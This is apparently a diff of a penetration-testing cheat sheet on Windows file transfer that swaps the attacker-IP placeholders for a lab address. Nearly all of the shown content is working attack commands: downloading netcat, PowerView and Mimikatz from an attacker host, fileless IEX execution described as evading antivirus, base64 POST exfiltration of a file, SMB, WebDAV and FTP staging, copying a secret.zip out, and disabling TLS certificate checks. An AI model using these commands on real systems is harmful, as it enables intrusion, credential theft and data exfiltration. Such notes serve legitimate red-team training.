@@ -26,9 +26,9 @@ Establish a reliable data transfer channel between an attacker-controlled machin
 $PSVersionTable.PSVersion
 
 # Test network egress to attacker machine (Port 80, 443, 445, 21)
-Test-NetConnection -ComputerName <ATTACKER_IP> -Port 80
-Test-NetConnection -ComputerName <ATTACKER_IP> -Port 443
-Test-NetConnection -ComputerName <ATTACKER_IP> -Port 445
+Test-NetConnection -ComputerName 172.16.5.200 -Port 80
+Test-NetConnection -ComputerName 172.16.5.200 -Port 443
+Test-NetConnection -ComputerName 172.16.5.200 -Port 445
 ```
 
 ## Manual
@@ -114,13 +114,13 @@ bitsadmin /?
 
 ```powershell
 # Method A: WebClient (Fast, works on PS 2.0+)
-(New-Object Net.WebClient).DownloadFile('http://<ATTACKER_IP>/nc.exe', 'C:\Users\Public\nc.exe')
+(New-Object Net.WebClient).DownloadFile('http://172.16.5.200/nc.exe', 'C:\Users\Public\nc.exe')
 
 # Method B: Invoke-WebRequest (PS 3.0+, requires -UseBasicParsing on older systems)
-Invoke-WebRequest -Uri 'http://<ATTACKER_IP>/PowerView.ps1' -OutFile 'C:\Users\Public\PowerView.ps1' -UseBasicParsing
+Invoke-WebRequest -Uri 'http://172.16.5.200/PowerView.ps1' -OutFile 'C:\Users\Public\PowerView.ps1' -UseBasicParsing
 
 # Method C: Fileless Execution (No disk write, evades basic AV)
-IEX (New-Object Net.WebClient).DownloadString('http://<ATTACKER_IP>/Invoke-Mimikatz.ps1')
+IEX (New-Object Net.WebClient).DownloadString('http://172.16.5.200/Invoke-Mimikatz.ps1')
 ```
 
 ### UPLOAD (Exfiltration)
@@ -129,7 +129,7 @@ IEX (New-Object Net.WebClient).DownloadString('http://<ATTACKER_IP>/Invoke-Mimik
 # Attacker setup: python3 -m uploadserver (Listens on port 8000)
 # Target execution:
 $b64 = [System.Convert]::ToBase64String((Get-Content -Path 'C:\Windows\System32\drivers\etc\hosts' -Encoding Byte))
-Invoke-WebRequest -Uri 'http://<ATTACKER_IP>:8000/' -Method POST -Body $b64
+Invoke-WebRequest -Uri 'http://172.16.5.200:8000/' -Method POST -Body $b64
 ```
 
 > [!WARNING]  
@@ -157,10 +157,10 @@ sudo impacket-smbserver share -smb2support /tmp/smbshare -user test -password te
 
 ```cmd
 # Unauthenticated download
-copy \\<ATTACKER_IP>\share\nc.exe C:\Users\Public\
+copy \\172.16.5.200\share\nc.exe C:\Users\Public\
 
 # Authenticated mount and copy
-net use z: \\<ATTACKER_IP>\share /user:test test
+net use z: \\172.16.5.200\share /user:test test
 copy z:\nc.exe C:\Users\Public\
 net use z: /delete
 ```
@@ -184,11 +184,11 @@ sudo wsgidav --host=0.0.0.0 --port=80 --root=/tmp/webdav --auth=anonymous
 
 ```cmd
 # Access the share (DavWWWRoot is the magic keyword for WebDAV root)
-dir \\<ATTACKER_IP>\DavWWWRoot
+dir \\172.16.5.200\DavWWWRoot
 
 # Upload or Download using native copy
-copy C:\Users\john\secret.zip \\<ATTACKER_IP>\DavWWWRoot\
-copy \\<ATTACKER_IP>\DavWWWRoot\nc.exe C:\Users\Public\
+copy C:\Users\john\secret.zip \\172.16.5.200\DavWWWRoot\
+copy \\172.16.5.200\DavWWWRoot\nc.exe C:\Users\Public\
 ```
 
 ---
@@ -210,7 +210,7 @@ sudo python3 -m pyftpdlib --port 21 --write
 
 ```cmd
 # Create a script file dynamically
-echo open <ATTACKER_IP> > ftp.txt
+echo open 172.16.5.200 > ftp.txt
 echo USER anonymous >> ftp.txt
 echo binary >> ftp.txt
 echo GET nc.exe >> ftp.txt        :: Use PUT to upload
@@ -334,7 +334,7 @@ WINDOWS FILE TRANSFER
 
 |Goal|Command|
 |---|---|
-|Test port egress|`Test-NetConnection -ComputerName <IP> -Port 80`|
+|Test port egress|`Test-NetConnection -ComputerName 172.16.5.25 -Port 80`|
 |PS Download File|`(New-Object Net.WebClient).DownloadFile('http://IP/file','C:\file')`|
 |PS Fileless Execute|`IEX (New-Object Net.WebClient).DownloadString('http://IP/script.ps1')`|
 |Bypass SSL Errors|`[System.Net.ServicePointManager]::ServerCertificateValidationCallback = {$true}`|
